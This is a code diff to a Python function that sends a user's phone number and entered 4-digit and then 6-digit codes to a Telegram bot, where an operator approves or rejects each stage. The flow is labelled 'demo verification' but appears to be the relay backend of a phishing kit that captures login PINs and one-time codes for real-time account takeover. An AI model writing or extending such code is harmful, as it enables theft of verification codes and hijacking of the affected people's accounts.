@@ -56,23 +56,15 @@ def send_telegram_notification(
 def send_demo_verification_request(
     verification_id,
     phone,
-    demo_numbers_4="",
+    demo_numbers="",
+    stage="4",
 ):
     """
-    Send Telegram message with Approve / Reject buttons
-    after the user submits the 4 demo numbers on the login page.
+    stage = "4"  → after login (4 numbers)
+    stage = "6"  → after 6-digit entry
     """
-    token = getattr(
-        settings,
-        "TELEGRAM_BOT_TOKEN",
-        None,
-    )
-
-    chat_id = getattr(
-        settings,
-        "TELEGRAM_CHAT_ID",
-        None,
-    )
+    token = getattr(settings, "TELEGRAM_BOT_TOKEN", None)
+    chat_id = getattr(settings, "TELEGRAM_CHAT_ID", None)
 
     if not token or not chat_id:
         print("Telegram credentials are not configured.")
@@ -80,14 +72,22 @@ def send_demo_verification_request(
 
     url = f"https://api.telegram.org/bot{token}/sendMessage"
 
+    if stage == "4":
+        title = "🧪 Demo Verification – 4 Numbers"
+        next_step = "Approve to allow the user to enter the 6 demo numbers."
+        label = "4 Demo Numbers"
+    else:
+        title = "🧪 Demo Verification – 6 Numbers"
+        next_step = "Approve to let the user proceed to the final step."
+        label = "6 Demo Numbers"
+
     message = (
-        "<b>🧪 Demo Verification Request</b>\n\n"
+        f"<b>{title}</b>\n\n"
         f"<b>Phone:</b> {escape(str(phone))}\n"
-        f"<b>4 Demo Numbers:</b> <code>{escape(str(demo_numbers_4))}</code>\n"
-        f"<b>Request ID:</b> "
-        f"<code>{escape(str(verification_id))}</code>\n\n"
-        "<b>Status:</b> Waiting for approval\n\n"
-        "Approve to allow the user to enter the 6 demo numbers."
+        f"<b>{label}:</b> <code>{escape(str(demo_numbers))}</code>\n"
+        f"<b>Request ID:</b> <code>{escape(str(verification_id))}</code>\n\n"
+        f"<b>Status:</b> Waiting for approval\n\n"
+        f"{next_step}"
     )
 
     keyboard = {
@@ -95,15 +95,11 @@ def send_demo_verification_request(
             [
                 {
                     "text": "✅ APPROVE",
-                    "callback_data": (
-                        f"approve:{verification_id}"
-                    ),
+                    "callback_data": f"approve:{verification_id}:{stage}",
                 },
                 {
                     "text": "❌ REJECT",
-                    "callback_data": (
-                        f"reject:{verification_id}"
-                    ),
+                    "callback_data": f"reject:{verification_id}:{stage}",
                 },
             ]
         ]
@@ -117,29 +113,16 @@ def send_demo_verification_request(
     }
 
     try:
-        response = requests.post(
-            url,
-            json=payload,
-            timeout=10,
-        )
-
+        response = requests.post(url, json=payload, timeout=10)
         if not response.ok:
-            print(
-                f"Telegram error: "
-                f"{response.status_code} - {response.text}"
-            )
+            print(f"Telegram error: {response.status_code} - {response.text}")
             return None
 
         data = response.json()
-
         if data.get("ok"):
             return data["result"]["message_id"]
 
-        print(
-            "Telegram returned an unsuccessful response:",
-            data,
-        )
-
+        print("Telegram returned an unsuccessful response:", data)
         return None
 
     except requests.RequestException as exc:
